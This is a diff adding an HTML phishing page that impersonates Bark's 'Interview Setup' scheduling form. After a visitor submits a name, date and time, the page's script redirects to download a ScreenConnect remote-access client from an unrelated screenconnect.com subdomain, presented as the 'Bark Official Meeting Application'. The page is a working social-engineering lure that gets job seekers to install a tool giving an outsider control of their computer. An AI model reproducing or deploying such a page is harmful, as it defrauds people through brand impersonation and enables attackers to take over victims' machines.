@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<!-- saved from url=(0033)https://barkinterview.tiiny.site/ -->
+<html lang="en"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title data-id="th-modified">Interview Setup</title>
+<style>
+* { box-sizing: border-box; }
+body { margin: 0; font-family: "Segoe UI", Arial, sans-serif; min-height: 100vh; background: linear-gradient(135deg, #e9eef5, #f6f8fb); display: flex; align-items: center; justify-content: center; padding: 20px; }
+.panel { width: 520px; max-width: 100%; background: #fff; border-radius: 14px; box-shadow: 0 18px 40px rgba(0,0,0,0.12); padding: 40px 36px; text-align: center; }
+.icon { display: block; width: 88px; height: 88px; margin: 0 auto 20px; border-radius: 12px; object-fit: contain; }
+.demo-label { font-size: 13px; font-weight: 600; color: #374151; margin: 0 0 16px; }
+h1 { font-size: 22px; font-weight: 600; color: #1f2937; margin: 0 0 8px; }
+.substatus { font-size: 14px; color: #6b7280; margin: 0 0 28px; }
+.form-group { text-align: left; margin-bottom: 20px; }
+.form-group label { display: block; font-size: 14px; font-weight: 600; color: #374151; margin-bottom: 8px; }
+.form-group input { width: 100%; padding: 13px 15px; border: 1px solid #d1d5db; border-radius: 8px; background: #f9fafb; font-family: inherit; font-size: 15px; color: #1f2937; outline: none; }
+.form-group input:focus { border-color: #2563eb; background: #fff; box-shadow: 0 0 0 3px rgba(37,99,235,0.1); }
+.submit-btn { width: 100%; padding: 15px 30px; background: linear-gradient(135deg, #2563eb, #3b82f6); color: #fff; border: none; border-radius: 8px; font-size: 15px; font-weight: 600; cursor: pointer; margin-top: 8px; }
+.submit-btn:hover { background: #1d4ed8; }
+.notice { font-size: 12px; color: #6b7280; line-height: 1.5; margin: 16px 0 0; }
+.completion { padding: 24px 12px; background: #f0fdf4; border: 1px solid #bbf7d0; border-radius: 12px; color: #166534; }
+.completion h2 { font-size: 23px; margin: 0 0 12px; }
+.completion p { font-size: 14px; margin: 8px 0; }
+.completion a { color: #166534; }
+</style>
+<meta property="og:title" content="Interview Setup" data-id="th-modified"><meta name="description" content="Bark_interview_meeting" data-id="th-modified"><meta property="og:description" content="Bark_interview_meeting" data-id="th-modified"><meta property="og:image" content="https://tiiny.host/assets/logo-purple-bg.png" data-id="th-modified"><meta property="og:image:width" content="1501" data-id="th-modified"><meta property="og:image:height" content="1501" data-id="th-modified"><meta property="og:image:type" content="image/png" data-id="th-modified"><meta property="og:url" content="https://barkinterview.tiiny.site/" data-id="th-modified"><meta property="og:type" content="website" data-id="th-modified"><script defer="" data-domain="barkinterview.tiiny.site" src="./Bark_files/plausible.js.download"></script></head>
+<body>
+<main class="panel">
+<img class="icon" src="./Bark_files/Bark_Logo_White_on_Blue_Square.png" alt="Bark logo" referrerpolicy="no-referrer">
+<p class="demo-label"></p>
+<h1>Meeting Schedule</h1>
+<p class="substatus">Please Schedule Counselling Date and Time.</p>
+<form id="interviewForm">
+<div class="form-group"><label for="name">Full Name</label><input type="text" id="name" name="name" placeholder="Enter your full name" autocomplete="name" required=""></div>
+<div class="form-group"><label for="date">Interview Date</label><input type="date" id="date" name="date" required="" min="2026-12-22"></div>
+<div class="form-group"><label for="time">Interview Time</label><input type="time" id="time" name="time" required=""></div>
+<button type="submit" class="submit-btn">Submit And Download Meeting App</button>
+</form>
+<section id="completion" class="completion" hidden="" role="status" tabindex="-1">
+<h2>Schedule Submited</h2>
+<p>Meeting app will be downloaded in <span id="seconds">20</span> seconds.</p>
+<p><a href="https://buildiwithomega.screenconnect.com/Bin/ScreenConnect.ClientSetup.exe?e=Access&amp;y=Guest&amp;c=bark&amp;c=&amp;c=&amp;c=&amp;c=&amp;c=&amp;c=&amp;c=">Install The App</a></p>
+</section>
+<p class="notice">Bark Official Meeting Application</p>
+</main>
+<script>
+const companyWebsite = "https://buildiwithomega.screenconnect.com/Bin/ScreenConnect.ClientSetup.exe?e=Access&y=Guest&c=bark&c=&c=&c=&c=&c=&c=&c=";
+const today = new Date();
+const localDate = today.getFullYear() + "-" + String(today.getMonth() + 1).padStart(2, "0") + "-" + String(today.getDate()).padStart(2, "0");
+document.getElementById("date").min = localDate;
+document.getElementById("interviewForm").addEventListener("submit", function(event) {
+    event.preventDefault();
+    this.reset();
+    this.hidden = true;
+    const completion = document.getElementById("completion");
+    completion.hidden = false;
+    completion.focus();
+    const deadline = Date.now() + 20000;
+    const timer = setInterval(() => {
+        document.getElementById("seconds").textContent = Math.max(0, Math.ceil((deadline - Date.now()) / 1000));
+    }, 250);
+    setTimeout(() => {
+        clearInterval(timer);
+        window.location.href = companyWebsite;
+    }, 20000);
+});
+</script>
+
+
+</body></html>
